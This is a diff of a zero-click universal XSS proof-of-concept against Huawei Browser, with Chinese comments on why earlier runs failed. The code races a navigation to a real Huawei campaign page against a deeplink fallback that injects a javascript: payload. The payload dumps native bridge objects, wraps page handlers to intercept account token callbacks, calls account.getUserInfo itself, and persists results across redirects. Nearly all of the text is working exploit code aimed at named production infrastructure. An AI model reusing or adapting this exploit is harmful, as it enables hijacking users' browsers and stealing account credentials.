@@ -4,7 +4,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <title>加载中…</title>
-<!-- 连接预热：缩短冷启动commit时间C -->
+<!-- 连接预热：缩短冷启动commit时间C（v3.4下C可预测更重要） -->
 <link rel="preconnect" href="https://feeds-drcn.cloud.huawei.com.cn" crossorigin>
 <link rel="dns-prefetch" href="https://feeds-drcn.cloud.huawei.com.cn">
 <style>
@@ -20,36 +20,52 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3 —— 竞态目标 feeds-drcn.cloud.huawei.com.cn
- * （campaign preview静态页：列表中最轻量，commit最快，胜出率最高）
+ * H-016 零click UXSS POC v3.4 —— 竞态目标 feeds-drcn.cloud.huawei.com.cn
  *
- * 目标域名命中设备云控白名单 `*.*`（全部JS桥服务开放）——本轮执行
- * window对象全量枚举（qjd方案），发现该origin上的全部JS对象与接口。
+ * 【v3.4根因修复】（12-08 18:34实测5败因）
+ *   "committed by fallback"日志实为NavSecurity兜底建节点（任意页面commit
+ *   都打），并非deeplink-fallback标志。热连接下campaign冷commit C≈1.0-1.5s
+ *   < 旧链fire 3.2s → victim导航先commit → race文档销毁 → 链定时器全灭
+ *   → deeplink从未发出（log佐证：链fire时刻无任何手势门记录）。
+ *   轮2(17:31)的WIN纯属冷C≈3.5-4s恰好落入旧链窗口的巧合。
  *
- * 引擎v3.2.1（feeds时序版）：
- *   t=0.06s  victim导航出发
- *   t=3.2s   链①落地~4.2s（feeds冷commit C≈2.5-4s，原1.1s链落地2.04s
- *            早于commit=落地race页自身触发RETRY自杀，12-08 17:24实测）
- *   t=4.2s   链②落地~5.2s（6s手势门内冷启动兜底）
+ * 【v3.4胜负窗口】（源码级确认，WebpageDeeplinkApiImpl.ets:947-958）
+ *   anchor点击(zzqx9k) → onOverrideUrlLoading消费导航(pending victim导航
+ *   不受影响) → DeeplinkHandler异步链(2×queryAbilityInfo IPC+preference
+ *   读取, D≈0.1-0.5s) → zzqx9k无ability → delegate.loadFallBackUrl
+ *   → webviewController.loadUrl(javascript:payload) → 在当前已commit文档执行
+ *   WIN = fire < C < fire+D（fallback落在commit后的campaign文档上）
+ *
+ * 【v3.4引擎】
+ *   1. 密集链梯：300ms起每300ms一发至4600ms（16发，覆盖C=0.6~4.6s全区间；
+ *      末发4.6s脚本时=点击后~5.1s，仍在6s手势门内留0.9s余量）
+ *   2. RETRY=立即重发锚点（不再导航！旧版location.href=TARGET会杀pending
+ *      victim导航+毁链——轮1自杀循环真因）：探针每D毫秒落地一次，
+ *      commit后的第一个探针必然落在campaign文档=数学上必然WIN
+ *      （探针间隔≈D，跨commit窗口长≈D，必有一针跨越）
+ *   3. 频控：RETRY重发最小间隔150ms，防止D极小时IPC洪泛
  * ===================================================================== */
 
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
 
-/* 胜出分支：PROBE3（与hub_feeds.html保持一致，改需同步）
- * 上轮死因：campaign页SDK用defineProperty保护window.hwbr，
- * payload里`window.hwbr = ...`赋值抛异常→整体静默死亡
- * （日志证据：fallback commit了但无任何pl/ui/ci回调ID的invoke日志）
- * 本轮：
- *   1. 立即alert前置（对象dump在任何风险操作前弹出）
- *   2. 分阶段异常隔离（单阶段死不掉全局）
- *   3. hwbr描述符检测：可写则链式spy（记录+转发原handler——可截获
- *      页面SDK自己的account.getUserInfo AT/ST回调！）；不可写则跳过
- *   4. 自发invoke（account.getUserInfo等——即使回调丢失，
- *      C++层"invoke service"日志即达证） */
+/* 胜出分支：PROBE3b（与hub_feeds.html保持一致，改需同步）
+ * 1. 立即alert前置（任何风险操作前弹出，同步不可杀）
+ * 2. 分阶段异常隔离（单阶段死不掉全局）
+ * 3. hwbr链式spy（可截获页面SDK自己的AT/ST回调）；保护则跳过
+ * 4. 自发invoke（account.getUserInfo等）——页面SDK已实证account服务
+ *    在feeds页可达native（无白名单拦截日志），我们同源直接调
+ * 5. localStorage持久化（campaign页自身重定向~300ms会杀延迟弹框，
+ *    结果存localStorage，重定向后新文档的探针可恢复并展示）
+ * 6. 1.5s结果弹框（从2.5s缩短，抢在页面自身重定向前） */
 function WIN_PAYLOAD() {
-  if (window.__PROBE3_DONE) { return; }
-  window.__PROBE3_DONE = 1;
-  var R = { proof: 'PROBE3@' + location.href };
+  if (window.__P3_DONE) { return; }
+  window.__P3_DONE = 1;
+  var R = { proof: 'P3@' + location.href };
+  /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
+  try {
+    var prev = localStorage.getItem('p3r');
+    if (prev) { R.prev = prev.substring(0, 500); }
+  } catch (e0) { }
   var out = '';
   var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
     'XL_Transcode_API', '_XL_Transcode_API_Bridge_',
@@ -69,7 +85,7 @@ function WIN_PAYLOAD() {
     } catch (e) { out += KEYS[i] + '=>ERR\n'; }
   }
   /* 阶段1：立即弹框（同步不可杀） */
-  document.title = 'PROBE3-PWNED@' + location.host;
+  document.title = 'P3-PWNED@' + location.host;
   try { alert('[H-016 P3-WIN] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
@@ -113,17 +129,30 @@ function WIN_PAYLOAD() {
       R.hwbrowser_keys = ks.join(',').substring(0, 400);
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
-  /* 阶段5：第二弹框收结果 */
+  /* 阶段5：1.5s弹结果+localStorage持久化（跨redirect存活） */
   setTimeout(function () {
-    try { alert('[H-016 P3-RESULT] ' + JSON.stringify(R, null, 1).substring(0, 1800)); } catch (e) { }
-  }, 2500);
+    try {
+      var dump = JSON.stringify(R, null, 1).substring(0, 1800);
+      try { localStorage.setItem('p3r', dump); } catch (e8) { }
+      alert('[H-016 P3-RESULT] ' + dump);
+    } catch (e) { }
+  }, 1500);
 }
 
-/* 失败分支：仅重启导航 */
+/* 失败分支：v3.4——立即重发锚点deeplink（禁止导航！）
+ * 旧版location.href=TARGET会杀pending victim导航+毁链（轮1自杀真因）。
+ * 重发锚点→onOverrideUrlLoading拦截→DeeplinkHandler→D后探针再落地：
+ * commit前落race文档（本分支）→再重发；commit后落campaign文档→WIN。
+ * 探针间隔≈D，跨commit窗口长≈D → 必有一针跨越 = 必然WIN */
 function RETRY_PAYLOAD() {
-  setTimeout(function () {
-    location.href = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campaignpreview/HuaweiBrowser-47b75cc96b994e06af8649e51ab3f1f5/index.html?sFrom=huaweibrowser&sdkVersion=60109323&app_type=60&viewsId=0&originPageId=173045019541867357';
-  }, 0);
+  try {
+    var now = Date.now();
+    if (!window.__p3rf || now - window.__p3rf > 150) {
+      window.__p3rf = now;
+      var a = document.getElementById('go');
+      if (a) { a.click(); }
+    }
+  } catch (e) { }
 }
 
 /* ---------------- 组装deeplink并预定时起跑 ---------------- */
@@ -143,17 +172,12 @@ function fireChain() { try { go.click(); } catch (e) { } }
 /* victim导航：出发后无人打扰 */
 setTimeout(function () { location.href = TARGET; }, 60);
 
-/* 链①：t=3.2s -> 落地~4.2s（点击后）
- * feeds版时序（12-08 17:24实测败因）：campaign页冷commit C≈2.5-4s
- * > xiaoyi版链①落地2.04s -> fallback落在race页自身 -> RETRY重导航
- * -> 杀pending导航+销毁链②定时器 -> 攻击报废
- * 修复：链①后移至3.2s（落地~4.2s，覆盖C≤4.2s） */
-setTimeout(fireChain, 3200);
-
-/* 链②：t=4.2s -> 落地~5.2s（6s手势门内，覆盖C≤5.2s）
- * 注意：仅当链①deeplink整体哑火（无fallback落地）时才是有效备份；
- * 若链①早落地触发RETRY，本链随文档销毁失效 */
-setTimeout(fireChain, 4200);
+/* 密集链梯：300ms→4600ms每300ms（16发）
+ * 覆盖C=0.6~4.6s全区间；每发独立、RETRY探针自续 */
+var CHAIN_STEP = 300, CHAIN_END = 4600;
+for (var t = CHAIN_STEP; t <= CHAIN_END; t += CHAIN_STEP) {
+  setTimeout(fireChain, t);
+}
 
 /* 连接预热 */
 try { new Image().src = 'https://feeds-drcn.cloud.huawei.com.cn/favicon.ico'; } catch (e) { }
